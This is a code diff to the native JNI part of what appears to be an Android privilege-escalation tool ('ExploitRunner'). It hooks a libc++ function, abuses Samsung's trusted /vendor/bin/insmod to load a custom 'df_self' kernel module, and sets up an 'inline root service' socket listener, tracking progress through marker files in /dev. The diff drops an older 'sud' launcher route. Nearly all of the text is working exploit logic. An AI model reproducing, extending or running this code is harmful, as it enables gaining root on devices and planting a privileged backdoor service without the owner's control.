@@ -698,7 +698,6 @@ JNIEXPORT jint JNICALL
 Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((unused)),
                                                jobject reporter_obj,
                                                jstring koTargetPath,
-                                               jstring sudPath,
                                                jint encapPort, jint spi,
                                                jbyteArray aesCbcKey,
                                                jbyteArray hmacKey, jint icvLen,
@@ -735,24 +734,6 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     struct PatchRestore libcxx_r = {0};
 
     int rc = 3;
-    char sud_launcher[64] = {0};
-    const char *sud = (*env)->GetStringUTFChars(env, sudPath, NULL);
-    if (!sud) {
-        REPORTLN("staged sud path is unavailable");
-        goto done;
-    }
-    size_t sud_len = strlen(sud);
-    if (sud_len == 0 || sud_len >= sizeof(sud_launcher)) {
-        (*env)->ReleaseStringUTFChars(env, sudPath, sud);
-        REPORTLN("staged sud path exceeds the 64-byte shellcode buffer");
-        goto done;
-    }
-    memcpy(sud_launcher, sud, sud_len + 1);
-    (*env)->ReleaseStringUTFChars(env, sudPath, sud);
-    if (access(sud_launcher, X_OK) != 0) {
-        REPORTLN("staged sud is not executable: %s (%s)", sud_launcher, strerror(errno));
-        goto done;
-    }
     if (window_abort_requested(reporter)) {
         rc = 4;
         goto done;
@@ -762,11 +743,10 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
         rc = 4;
         goto done;
     }
-    /* patch_ko has finished using the vendor target. Reuse its 64-byte
-     * in-payload buffer for the exact staged sud path, without growing it. */
-    memcpy(libcxx_ko_target, sud_launcher, sizeof(sud_launcher));
-    REPORTLN("* sud exec launcher validated: %s", sud_launcher);
-    REPORTLN("@phase native_sud_launcher");
+    /* Keep the exact vendor path in the payload: the trusted Samsung
+     * /vendor/bin/insmod loads the verified df_self image from this file. */
+    REPORTLN("* trusted df_self loader: /vendor/bin/insmod -> vendor_modprobe");
+    REPORTLN("@phase native_dfself_loader");
     REPORTLN("@phase native_patch_libcxx");
     if (prepare_hook("/system/lib64/libc++.so",
                      "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
@@ -803,31 +783,29 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     int early_df = has_marker("/dev/df");
     int early_hook = has_marker("/dev/dfH");
     int early_clone_fail = has_marker("/dev/dfC1");
+    int early_grandclone_fail = has_marker("/dev/dfC2");
+    int early_grandchild = has_marker("/dev/dfG0");
+    int early_exec = has_marker("/dev/dfX0");
+    int early_exec_fail = has_marker("/dev/dfE1");
     int early_r0 = has_marker("/dev/dfr0");
     int early_r1 = has_marker("/dev/dfr1");
     int early_wb = has_marker("/dev/dfWB");
+    int early_socket_fail = has_marker("/dev/dfSK");
+    int early_bind_fail = has_marker("/dev/dfBT");
+    int early_listen_fail = has_marker("/dev/dfLI");
     int early_daemon = has_marker("/dev/dfm0");
-    int early_exec = has_marker("/dev/dfX0");
-    int early_exec_fail = has_marker("/dev/dfE1");
     int early_rooted = has_marker("/dev/dfROOTED");
-    if (early_df) REPORTLN("pre-arm marker: libc++ mutex exists");
-    if (early_hook) REPORTLN("pre-arm marker: hook-fire marker exists");
-    if (early_r0) REPORTLN("pre-arm marker: df_self insmod exit 0");
-    if (early_r1) REPORTLN("pre-arm marker: df_self insmod NONZERO");
-    if (early_wb) REPORTLN("pre-arm marker: zram writeback closed");
-    if (early_payload) REPORTLN("pre-arm marker: payload entry exists");
-    if (early_clone_fail) REPORTLN("pre-arm marker: clone failure exists");
-    if (early_daemon) REPORTLN("pre-arm marker: sud process marker exists");
-    if (early_exec) REPORTLN("pre-arm marker: sud exec marker exists");
-    if (early_exec_fail) REPORTLN("pre-arm marker: sud exec failure exists");
-    if (early_rooted) REPORTLN("pre-arm marker: root identity marker exists");
-    REPORTLN("pre-arm markers: p0=%d df=%d hook=%d c1=%d r0=%d r1=%d wb=%d daemon=%d x0=%d e1=%d rooted=%d",
+    REPORTLN("pre-arm markers: p0=%d df=%d hook=%d c1=%d c2=%d g0=%d x0=%d e1=%d r0=%d r1=%d wb=%d sk=%d bt=%d li=%d daemon=%d rooted=%d",
              early_payload, early_df, early_hook, early_clone_fail,
-             early_r0, early_r1, early_wb, early_daemon,
-             early_exec, early_exec_fail, early_rooted);
+             early_grandclone_fail, early_grandchild, early_exec,
+             early_exec_fail, early_r0, early_r1, early_wb,
+             early_socket_fail, early_bind_fail, early_listen_fail,
+             early_daemon, early_rooted);
     if (early_payload || early_df || early_hook || early_clone_fail
-            || early_r0 || early_r1 || early_wb || early_daemon
-            || early_exec || early_exec_fail || early_rooted) {
+            || early_grandclone_fail || early_grandchild || early_exec
+            || early_exec_fail || early_r0 || early_r1 || early_wb
+            || early_socket_fail || early_bind_fail || early_listen_fail
+            || early_daemon || early_rooted) {
         REPORTLN("***ABORT***: exploit markers appeared before hook arming");
         rc = 3;
         goto done;
@@ -847,8 +825,8 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     }
     /* Log before the checkpoint: reporting that exact phase releases the
      * Java property traffic and may fire the armed hook immediately. */
-    REPORTLN("* triggering full clone + exec sud route (df_self skipped)...");
-    REPORTLN("@phase native_fullclone_exec_trigger");
+    REPORTLN("* triggering trusted df_self + inline root service; no sud exec...");
+    REPORTLN("@phase native_dfself_broker_trigger");
     createOrphanProcess(reporter);
 
     static const struct {
@@ -859,20 +837,28 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
         int         rc;
         int         need_fresh; /* accept only if mtime >= trigger time */
     } markers[] = {
-        /* Check later-stage evidence first: a panic can arrive between two
-         * polls. These markers come from this shellcode or the packaged sud. */
-        { "/dev/dfE1", "sud execve failed; inspecting dfws", "native_sud_exec_failed", 8, 3, 0 },
-        { "/dev/dfm0", "sud process started; socket and id still unproven", "native_sud_started", 7, -1, 0 },
-        { "/dev/dfC1", "full clone failed after all retries", "native_clone_failed", 5, 3, 0 },
-        { "/dev/dfX0", "sud child reached execve", "native_sud_exec", 4, -1, 0 },
+        /* Later-stage evidence is checked first because a panic can arrive
+         * between polls. dfm0 is emitted only after bind + listen succeed. */
+        { "/dev/dfm0", "inline root service listening; id still unproven", "native_daemon_ready", 9, -1, 0 },
+        { "/dev/dfSK", "inline root socket creation failed", "native_socket_failed", 8, 3, 0 },
+        { "/dev/dfBT", "inline root bind failed", "native_bind_failed", 8, 3, 0 },
+        { "/dev/dfLI", "inline root listen failed", "native_listen_failed", 8, 3, 0 },
+        { "/dev/dfr1", "df_self loader returned NONZERO", "native_df_self_failed", 7, 3, 0 },
+        { "/dev/dfr0", "df_self loader returned zero", "native_df_self_loaded", 7, -1, 0 },
+        { "/dev/dfE1", "vendor insmod execve failed; inspecting dfws", "native_df_self_exec_failed", 6, 3, 0 },
+        { "/dev/dfWB", "df_self closed zram writeback", "native_df_self_writeback", 6, -1, 0 },
+        { "/dev/dfX0", "grandchild reached trusted vendor insmod execve", "native_df_self_exec", 5, -1, 0 },
+        { "/dev/dfC2", "df_self grandchild clone failed", "native_grandclone_failed", 4, 3, 0 },
+        { "/dev/dfG0", "df_self grandchild entered", "native_df_self_grandchild", 4, -1, 0 },
+        { "/dev/dfC1", "full clone failed after all retries", "native_clone_failed", 4, 3, 0 },
         { "/dev/dfH", "hook: fired fresh this run", "native_hook_fired", 3, -1, 0 },
         { "/dev/df", "libc++: mutex acquired", "native_hook_mutex", 2, -1, 0 },
         { "/dev/dfP0", "payload entered before uid/tid gate", "native_payload_entered", 1, -1, 0 },
     };
     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
     time_t t0 = time(NULL);
-    /* dfm0 comes from the packaged sud before bind. It only opens the
-     * Java verification window; socket + id must prove the actual privilege. */
+    /* dfm0 opens only the Java verification window. The exact id command
+     * and dfROOTED remain mandatory before any root declaration. */
     int saw_dfm0 = 0;
     int failure_rc = 0;
     int durable_rank = 0;
@@ -902,9 +888,9 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
                 int32_t status = 0;
                 ssize_t n = fd < 0 ? -1 : read(fd, &status, sizeof(status));
                 if (n == (ssize_t)sizeof(status))
-                    REPORTLN("sud execve return status: %d (negative errno)", (int)status);
+                    REPORTLN("vendor insmod execve return status: %d (negative errno)", (int)status);
                 else
-                    REPORTLN("sud execve status unavailable");
+                    REPORTLN("vendor insmod execve status unavailable");
                 if (fd >= 0) close(fd);
             }
             if (markers[j].rc >= 0 && strcmp(markers[j].path, "/dev/dfm0"))
@@ -916,7 +902,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
         }
         if (saw_dfm0) {
             rc = 0;
-            REPORTLN("***SUD PROCESS MARKER*** (dfm0; socket + id uid=0 still required)");
+            REPORTLN("***INLINE ROOT SERVICE*** (dfm0; exact id uid=0 still required)");
             if (!g_fast_mode) {
                 int sec;
                 for (sec = 0; sec < 300 && !g_window_close; sec++) {
@@ -942,7 +928,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     REPORTLN("***FAILED***: check logs");
 done:
     REPORTLN("@phase native_cleanup");
-    if (rc == 3) REPORTLN("***FAILED***: failed to patch files");
+    if (rc == 3) REPORTLN("***FAILED***: patch, trusted loader, or inline service failed");
     REPORTLN("=== cleanup ===");
     restore_hook(&libcxx_r, reporter);
     fadvise_drop(kCrashDump, reporter);
